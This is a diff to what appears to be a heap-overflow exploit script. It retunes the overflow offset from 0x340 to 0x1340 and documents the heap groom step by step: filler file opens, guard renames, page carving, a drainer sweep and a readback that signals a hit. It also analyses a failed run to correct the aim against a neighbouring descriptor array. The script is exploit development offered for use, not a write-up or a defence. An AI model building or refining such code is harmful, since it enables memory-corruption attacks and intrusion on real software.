@@ -4,7 +4,8 @@
  *
  * Phase 1 of llm/HEAP-SOLVER-PLAN.md. It runs the whole construction from
  * llm/HANDOFF-PLACEMENT.md, then the solver wave: release, commit, an ascending sweep of
- * drainer renames, two guard renames and the trigger, with the aim fixed at 0x340. The sweep
+ * drainer renames, two guard renames and the trigger, with the aim at the two-page distance
+ * 0x1340. The sweep
  * exists because the class-42 free list's f cannot be read over IPC: the wave absorbs it one
  * chunk at a time, from f = 0 up, and the readback is the verdict.
  * Every attempt uses the only aim that cannot cross the array for any run size.
@@ -15,7 +16,7 @@
  *
  * A `readback=aliased` is the hit. The dose lines around the sweep are diagnostics -- they say
  * whether the guards carved a fresh class-42 page -- but the readback is the verdict, and a
- * miss at 0x340 is a short write, which is safe. A cross is impossible by construction
+ * miss at a short aim is a short write, which is safe. A cross is impossible by construction
  * (llm/SOLVER-GUIDELINES.md, ALLOC-19).
  *
  * The trigger fires on the payload's poll of the launch bytes -- once every drainer and guard
@@ -2896,11 +2897,18 @@ const RELEASE_LEAD_NS = 2000000n;
  * the array, not a copy length.
  */
 /*
- * The aim, and the length it forces on the path. A page of 0x330 chunks holds five of them
- * (5 x 0x330 = 0xFF0, 0x10 left over), so the trigger's copy is the fifth chunk of the page the
- * guards filled, at 0xCC0, and its tail at 0x340 lands exactly on P + 0x1000: the first byte of
- * the target span. 0x340 = 0x1000 - 4 x 0x330. The trigger's copy is in the guards' class even
- * though its path is longer, because the normaliser always allocates the same 0x301 scratch.
+ * The aim, and the length it forces on the path. The law is
+ * d = k * 0x1000 + 0x600 * j - 0xCC0: the trigger's 0x301 scratch is the fifth chunk of its
+ * class-42 page (0xCC0), and the descriptor array is chunk 0 (j = 0) of a class-51 slab whose
+ * base sits k pages above the scratch's page base.
+ *
+ * k = 1 put the scratch's page at P, the page the chain fills with 128 cmd-400 objects, and a
+ * page belongs to one class. The copy therefore landed in our own page, which is why the run of
+ * 2026-12-10 came back with seven identical replies, a proven dose, and `readback=original`
+ * with no neighbouring descriptor moved. The P fill adds one page between the two slabs, so the
+ * new aim crosses two pages: 0x1340 = 0x2000 - 4 * 0x330, one of the two distances the late
+ * chain measured on this build (0x2340 is the other one, k = 3). The normaliser still allocates
+ * its fixed 0x301 scratch, so the class-42 geometry holds and only the overflow grows.
  */
 /*
  * Six, the value the page-carving runs used: 0x1d20 (page + four chunks + transient) and
@@ -2909,7 +2917,7 @@ const RELEASE_LEAD_NS = 2000000n;
  * dose is known.
  */
 const SCRATCH_FILL = 6;
-const TRIGGER_AIM = 0x340;
+const TRIGGER_AIM = 0x1340;
 const TRIGGER_HEADER_BYTES = 0x12;
 const TRIGGER_PATH_BYTES = TRIGGER_AIM + TRIGGER_HEADER_BYTES + 1;
 /*
@@ -3021,7 +3029,7 @@ const WAVE_SLICES = 400;
 /*
  * One band, and it requires a page carve: 0x16c0 is a page plus one rename's chunks plus a
  * transient, 0x1d20 a page plus four chunks plus one. Four chunks without a page (0xCC0) means
- * the trigger's scratch sits in an old slab, where an aim of 0x340 cannot reach anything, so
+ * the trigger's scratch sits in an old slab, where the aim cannot reach the array, so
  * firing there spends a run for nothing. The band does not create determinism; it declines the
  * runs where the state is already known to be wrong.
  */
@@ -3455,9 +3463,9 @@ function preparePlacementWave(readerSession) {
      * Fillers for the path scratch slab. Opening a file runs the same 0x301 normaliser a rename
      * does, so these six opens occupy the chunks still free in the existing class-42 slab.
      * Without them the two guard renames take four chunks inside that old slab, the trigger's
-     * scratch lands at the ninth chunk of it, and an aim of 0x340 writes into unrelated heap.
+     * scratch lands at the ninth chunk of it, and the aim writes into unrelated heap.
      * With them the renames have to carve a fresh page, and the trigger's scratch becomes its
-     * fifth chunk -- the only configuration where 0x1000 - 4 * 0x330 can reach a target array.
+     * fifth chunk -- the only configuration where the aim's law holds.
      */
     const waveFillPaths = [];
 
